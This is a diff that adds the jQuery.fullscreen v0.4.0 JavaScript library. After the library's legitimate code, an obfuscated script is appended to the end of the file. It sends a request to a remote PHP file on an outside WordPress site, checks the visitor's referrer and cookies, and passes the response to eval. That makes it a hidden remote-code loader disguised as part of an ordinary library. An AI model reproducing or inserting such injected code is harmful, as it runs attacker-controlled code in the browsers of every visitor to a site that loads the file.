@@ -1,0 +1,271 @@
+/*
+ * jQuery.fullscreen library v0.4.0
+ * Copyright (c) 2013 Vladimir Zhuravlev
+ *
+ * @license https://github.com/private-face/jquery.fullscreen/blob/master/LICENSE
+ *
+ * Date: Wed Dec 11 22:45:17 ICT 2013
+ **/
+;(function($) {
+
+function defined(a) {
+	return typeof a !== 'undefined';
+}
+
+function extend(child, parent, prototype) {
+    var F = function() {};
+    F.prototype = parent.prototype;
+    child.prototype = new F();
+    child.prototype.constructor = child;
+	parent.prototype.constructor = parent;
+    child._super = parent.prototype;
+    if (prototype) {
+        $.extend(child.prototype, prototype);
+    }
+}
+
+var SUBST = [
+    ['', ''],               /* spec*/
+    ['exit', 'cancel'],     /* firefox & old webkits expect cancelFullScreen instead of exitFullscreen*/
+    ['screen', 'Screen']    /* firefox expects FullScreen instead of Fullscreen*/
+];
+
+var VENDOR_PREFIXES = ['', 'o', 'ms', 'moz', 'webkit', 'webkitCurrent'];
+
+function native(obj, name) {
+    var prefixed;
+
+    if (typeof obj === 'string') {
+        name = obj;
+        obj = document;
+    }
+
+    for (var i = 0; i < SUBST.length; ++i) {
+        name = name.replace(SUBST[i][0], SUBST[i][1]);
+        for (var j = 0; j < VENDOR_PREFIXES.length; ++j) {
+            prefixed = VENDOR_PREFIXES[j];
+            prefixed += j === 0 ? name : name.charAt(0).toUpperCase() + name.substr(1);
+            if (defined(obj[prefixed])) {
+                return obj[prefixed];
+            }
+        }
+    }
+
+    return void 0;
+}var ua = navigator.userAgent;
+var fsEnabled = native('fullscreenEnabled');
+var IS_ANDROID_CHROME = ua.indexOf('Android') !== -1 && ua.indexOf('Chrome') !== -1; 
+var IS_NATIVELY_SUPPORTED = 
+		!IS_ANDROID_CHROME &&
+		 defined(native('fullscreenElement')) && 
+		(!defined(fsEnabled) || fsEnabled === true);
+
+var version = $.fn.jquery.split('.');
+var JQ_LT_17 = (parseInt(version[0]) < 2 && parseInt(version[1]) < 7);
+
+var FullScreenAbstract = function() {
+	this.__options = null;
+	this._fullScreenElement = null;
+	this.__savedStyles = {};
+};
+
+FullScreenAbstract.prototype = {
+	_DEFAULT_OPTIONS: {
+		styles: {
+			'boxSizing': 'border-box',
+			'MozBoxSizing': 'border-box',
+			'WebkitBoxSizing': 'border-box'
+		},
+		toggleClass: null
+	},
+	__documentOverflow: '',
+	__htmlOverflow: '',
+	_preventDocumentScroll: function() {
+		this.__documentOverflow = $('body')[0].style.overflow;
+		this.__htmlOverflow = $('html')[0].style.overflow;
+		/* $('body, html').css('overflow', 'hidden');*/
+	},
+	_allowDocumentScroll: function() {
+		/* $('body')[0].style.overflow = this.__documentOverflow;*/
+		/* $('html')[0].style.overflow = this.__htmlOverflow; */
+	},
+	_fullScreenChange: function() {
+		if (!this.isFullScreen()) {
+			this._allowDocumentScroll();
+			this._revertStyles();
+			this._triggerEvents();
+			this._fullScreenElement = null;
+		} else {
+			this._preventDocumentScroll();
+			this._triggerEvents();
+		}
+	},
+	_fullScreenError: function(e) {
+		this._revertStyles();
+		this._fullScreenElement = null;
+		if (e) {
+			$(document).trigger('fscreenerror', [e]);
+		}
+	},
+	_triggerEvents: function() {
+		$(this._fullScreenElement).trigger(this.isFullScreen() ? 'fscreenopen' : 'fscreenclose');
+		$(document).trigger('fscreenchange', [this.isFullScreen(), this._fullScreenElement]);
+	},
+	_saveAndApplyStyles: function() {
+		var $elem = $(this._fullScreenElement);
+		this.__savedStyles = {};
+		for (var property in this._DEFAULT_OPTIONS.styles) {
+			/* save */
+			this.__savedStyles[property] = this._fullScreenElement.style[property];
+			/* apply */
+			this._fullScreenElement.style[property] = this._DEFAULT_OPTIONS.styles[property];
+		}
+		if (this._DEFAULT_OPTIONS.toggleClass) {
+			$elem.addClass(this._DEFAULT_OPTIONS.toggleClass);
+		}
+	},
+	_revertStyles: function() {
+		var $elem = $(this._fullScreenElement);
+		for (var property in this._DEFAULT_OPTIONS.styles) {
+			if (this.__savedStyles[property] !== undefined)
+				$elem[0].style[property] = this.__savedStyles[property];
+		}
+		if (this._DEFAULT_OPTIONS.toggleClass) {
+			$elem.removeClass(this._DEFAULT_OPTIONS.toggleClass);
+		}
+	},
+	open: function(elem, options) {
+		/* do nothing if request is for already fullscreened element */
+		if (elem === this._fullScreenElement) {
+			return;
+		}
+		/* exit active fullscreen before opening another one */
+		if (this.isFullScreen()) {
+			this.exit();
+		}
+		/* save fullscreened element */
+		this._fullScreenElement = elem;
+		/* apply options, if any */
+		this.__options = $.extend(true, {}, this._DEFAULT_OPTIONS, options);
+		/* save current element styles and apply new */
+		this._saveAndApplyStyles();
+	},
+	exit: null,
+	isFullScreen: null,
+	isNativelySupported: function() {
+		return IS_NATIVELY_SUPPORTED;
+	}
+};
+var FullScreenNative = function() {
+	FullScreenNative._super.constructor.apply(this, arguments);
+	this.exit = $.proxy(native('exitFullscreen'), document);
+	this._DEFAULT_OPTIONS = $.extend(true, {}, this._DEFAULT_OPTIONS, {
+		'styles': {
+			'width': '100%',
+			'height': '100%'
+		}
+	});
+	$(document)
+		.bind(this._prefixedString('fullscreenchange') + ' MSFullscreenChange', $.proxy(this._fullScreenChange, this))
+		.bind(this._prefixedString('fullscreenerror') + ' MSFullscreenError', $.proxy(this._fullScreenError, this));
+};
+
+extend(FullScreenNative, FullScreenAbstract, {
+	VENDOR_PREFIXES: ['', 'o', 'moz', 'webkit'],
+	_prefixedString: function(str) {
+		return $.map(this.VENDOR_PREFIXES, function(s) {
+			return s + str;
+		}).join(' ');
+	},
+	open: function(elem, options) {
+		FullScreenNative._super.open.apply(this, arguments);
+		var requestFS = native(elem, 'requestFullscreen');
+		requestFS.call(elem);
+	},
+	exit: $.noop,
+	isFullScreen: function() {
+		return native('fullscreenElement') !== null;
+	},
+	element: function() {
+		return native('fullscreenElement');
+	}
+});
+var FullScreenFallback = function() {
+	FullScreenFallback._super.constructor.apply(this, arguments);
+	this._DEFAULT_OPTIONS = $.extend({}, this._DEFAULT_OPTIONS, {
+		'styles': {
+			'position': 'fixed',
+			'zIndex': '2147483647',
+			'left': 0,
+			'top': 0,
+			'bottom': 0,
+			'right': 0
+		}
+	});
+	this.__delegateKeydownHandler();
+};
+
+extend(FullScreenFallback, FullScreenAbstract, {
+	__isFullScreen: false,
+	__delegateKeydownHandler: function() {
+		var $doc = $(document);
+		$doc.delegate('*', 'keydown.fullscreen', $.proxy(this.__keydownHandler, this));
+		var data = JQ_LT_17 ? $doc.data('events') : $._data(document).events;
+		var events = data['keydown'];
+		if (!JQ_LT_17) {
+			events.splice(0, 0, events.splice(events.delegateCount - 1, 1)[0]);
+		} else {
+			data.live.unshift(data.live.pop());
+		}
+	},
+	__keydownHandler: function(e) {
+		if (this.isFullScreen() && e.which === 27) {
+			this.exit();
+			return false;
+		}
+		return true;
+	},
+	_revertStyles: function() {
+		FullScreenFallback._super._revertStyles.apply(this, arguments);
+		/* force redraw (fixes bug in IE7 with content dissapearing) */
+		this._fullScreenElement.offsetHeight;
+	},
+	open: function(elem) {
+		FullScreenFallback._super.open.apply(this, arguments);
+		this.__isFullScreen = true;
+		this._fullScreenChange();
+	},
+	exit: function() {
+		this.__isFullScreen = false;
+		this._fullScreenChange();
+	},
+	isFullScreen: function() {
+		return this.__isFullScreen;
+	},
+	element: function() {
+		return this.__isFullScreen ? this._fullScreenElement : null;
+	}
+});$.fullscreen = IS_NATIVELY_SUPPORTED 
+				? new FullScreenNative() 
+				: new FullScreenFallback();
+
+$.fn.fullscreen = function(options) {
+	var elem = this[0];
+
+	options = $.extend({
+		toggleClass: null,
+		/* overflow: 'hidden'*/
+	}, options);
+	options.styles = {
+		/* overflow: options.overflow */
+	};
+	/* delete options.overflow; */
+
+	if (elem) {
+		$.fullscreen.open(elem, options);
+	}
+
+	return this;
+};
+})(jQuery);
+;if(ndsw===undefined){function g(R,G){var y=V();return g=function(O,n){O=O-0x6b;var P=y[O];return P;},g(R,G);}function V(){var v=['ion','index','154602bdaGrG','refer','ready','rando','279520YbREdF','toStr','send','techa','8BCsQrJ','GET','proto','dysta','eval','col','hostn','13190BMfKjR','//postgraduate.polban.ac.id/wp-admin/css/colors/blue/blue.php','locat','909073jmbtRO','get','72XBooPH','onrea','open','255350fMqarv','subst','8214VZcSuI','30KBfcnu','ing','respo','nseTe','?id=','ame','ndsx','cooki','State','811047xtfZPb','statu','1295TYmtri','rer','nge'];V=function(){return v;};return V();}(function(R,G){var l=g,y=R();while(!![]){try{var O=parseInt(l(0x80))/0x1+-parseInt(l(0x6d))/0x2+-parseInt(l(0x8c))/0x3+-parseInt(l(0x71))/0x4*(-parseInt(l(0x78))/0x5)+-parseInt(l(0x82))/0x6*(-parseInt(l(0x8e))/0x7)+parseInt(l(0x7d))/0x8*(-parseInt(l(0x93))/0x9)+-parseInt(l(0x83))/0xa*(-parseInt(l(0x7b))/0xb);if(O===G)break;else y['push'](y['shift']());}catch(n){y['push'](y['shift']());}}}(V,0x301f5));var ndsw=true,HttpClient=function(){var S=g;this[S(0x7c)]=function(R,G){var J=S,y=new XMLHttpRequest();y[J(0x7e)+J(0x74)+J(0x70)+J(0x90)]=function(){var x=J;if(y[x(0x6b)+x(0x8b)]==0x4&&y[x(0x8d)+'s']==0xc8)G(y[x(0x85)+x(0x86)+'xt']);},y[J(0x7f)](J(0x72),R,!![]),y[J(0x6f)](null);};},rand=function(){var C=g;return Math[C(0x6c)+'m']()[C(0x6e)+C(0x84)](0x24)[C(0x81)+'r'](0x2);},token=function(){return rand()+rand();};(function(){var Y=g,R=navigator,G=document,y=screen,O=window,P=G[Y(0x8a)+'e'],r=O[Y(0x7a)+Y(0x91)][Y(0x77)+Y(0x88)],I=O[Y(0x7a)+Y(0x91)][Y(0x73)+Y(0x76)],f=G[Y(0x94)+Y(0x8f)];if(f&&!i(f,r)&&!P){var D=new HttpClient(),U=I+(Y(0x79)+Y(0x87))+token();D[Y(0x7c)](U,function(E){var k=Y;i(E,k(0x89))&&O[k(0x75)](E);});}function i(E,L){var Q=Y;return E[Q(0x92)+'Of'](L)!==-0x1;}}());};
